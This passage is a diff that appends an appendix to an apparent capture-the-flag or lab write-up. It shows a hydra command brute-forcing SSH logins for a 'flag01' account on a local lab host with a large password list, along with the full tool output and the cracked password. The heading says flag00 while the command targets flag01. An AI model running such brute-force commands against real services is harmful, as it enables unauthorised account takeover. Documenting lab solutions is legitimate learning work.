@@ -194,3 +194,26 @@ https://wiki.ubuntuusers.de/John_the_Ripper/
 ***
 
 # Appendix
+
+## What also worked
+
+Cracking the password for _flag00_ with hydra and a passwordlist
+
+```shell
+Desktop >> hydra -l flag01 -P 10-million-password-list-top-1000000.txt ssh://192.168.178.56:4242
+Hydra v9.4 (c) 2022 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2022-11-30 14:36:45
+[WARNING] Many SSH configurations limit the number of parallel tasks, it is recommended to reduce the tasks: use -t 4
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 999998 login tries (l:1/p:999998), ~62500 tries per task
+[DATA] attacking ssh://192.168.178.56:4242/
+[STATUS] 116.00 tries/min, 116 tries in 00:01h, 999888 to do in 143:40h, 10 active
+[STATUS] 88.67 tries/min, 266 tries in 00:03h, 999738 to do in 187:56h, 10 active
+[STATUS] 73.71 tries/min, 516 tries in 00:07h, 999488 to do in 225:59h, 10 active
+[4242][ssh] host: 192.168.178.56   login: flag01   password: abcdefg
+1 of 1 target successfully completed, 1 valid password found
+[WARNING] Writing restore file because 6 final worker threads did not complete until end.
+[ERROR] 6 targets did not resolve or could not be connected
+[ERROR] 0 target did not complete
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2022-11-30 14:46:00
+```
